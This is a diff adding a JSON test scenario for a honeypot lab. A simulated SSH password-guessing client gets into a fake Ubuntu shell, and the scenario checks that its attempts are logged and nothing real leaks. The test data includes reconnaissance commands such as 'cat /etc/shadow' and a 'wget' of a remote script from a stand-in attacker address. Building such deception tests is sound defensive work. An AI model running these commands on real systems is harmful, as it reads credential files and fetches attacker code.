@@ -1,0 +1,51 @@
+{
+  "version": 1,
+  "id": "A-ssh-auth",
+  "category": "A",
+  "title": "SSH password guessing ends in a shell that serves only the persona",
+  "target_environment": "honeypot-lab",
+  "objective": "A password-guessing client fails, keeps guessing, is let in after the configured number of failures, and runs reconnaissance. Every attempt and command must be recorded, the shell must answer as the Ubuntu persona, and nothing from the real host may appear.",
+  "preconditions": [
+    {"kind": "target_in_scope", "target": "ssh"},
+    {"kind": "target_listening", "target": "ssh"}
+  ],
+  "synthetic_test_data": {
+    "user": "deploy",
+    "guess1": "synthetic-guess-1",
+    "guess2": "synthetic-guess-2",
+    "guess3": "synthetic-guess-3",
+    "guess4": "synthetic-guess-4"
+  },
+  "steps": [
+    {"id": "guess", "kind": "ssh", "target": "ssh", "user": "${user}",
+     "passwords": ["${guess1}", "${guess2}", "${guess3}", "${guess4}"],
+     "commands": ["id", "uname -a", "cat /etc/passwd", "cat /etc/shadow", "wget http://198.51.100.7/x.sh"]}
+  ],
+  "expected_behaviour": [
+    {"step": "guess", "auth_accepted": true, "why": "deceptiond accepts after three failures by default, so the client gets a shell to be observed in"},
+    {"step": "guess", "contains": "SSH-2.0-OpenSSH_8.9p1", "why": "the server claims Ubuntu 22.04's OpenSSH"},
+    {"step": "guess", "contains": "uid=1000(deploy) gid=1000(deploy)", "why": "id answers as the logged-in user"},
+    {"step": "guess", "contains": "mysql:x:113:119", "why": "the persona's passwd lists the service users"},
+    {"step": "guess", "contains": "unable to resolve host address", "why": "wget is answered, never run"}
+  ],
+  "forbidden_behaviour": [
+    {"step": "*", "matches": "\\$(1|5|6|y|2b)\\$", "why": "a password hash would mean a real shadow file"},
+    {"step": "*", "contains": "Saving to:", "why": "wget must not fetch anything"},
+    {"step": "*", "matches": "(?i)darwin|macos|/Users/", "why": "nothing about the real host may leak"}
+  ],
+  "execution_permissions": {
+    "targets": ["ssh"],
+    "protocols": ["tcp", "ssh"],
+    "max_connections": 2,
+    "max_send_bytes": 4096,
+    "timeout_seconds": 60
+  },
+  "evidence_requirements": [
+    {"service": "ssh", "kind": "auth.attempt", "step": "guess", "detail": {"user": "deploy", "accepted": "false"}, "min": 3, "why": "every failed guess is recorded"},
+    {"service": "ssh", "kind": "auth.attempt", "step": "guess", "detail": {"password": "synthetic-guess-4", "accepted": "true"}, "why": "the accepted guess is recorded"},
+    {"service": "ssh", "kind": "session.exec", "step": "guess", "detail": {"command": "cat /etc/shadow"}, "why": "commands are recorded"},
+    {"service": "ssh", "kind": "session.exec", "step": "guess", "detail": {"command": "wget http://198.51.100.7/x.sh"}, "why": "the download attempt is recorded, with its URL"}
+  ],
+  "success_criteria": ["expected_behaviour_holds", "no_forbidden_behaviour", "evidence_captured"],
+  "cleanup": []
+}
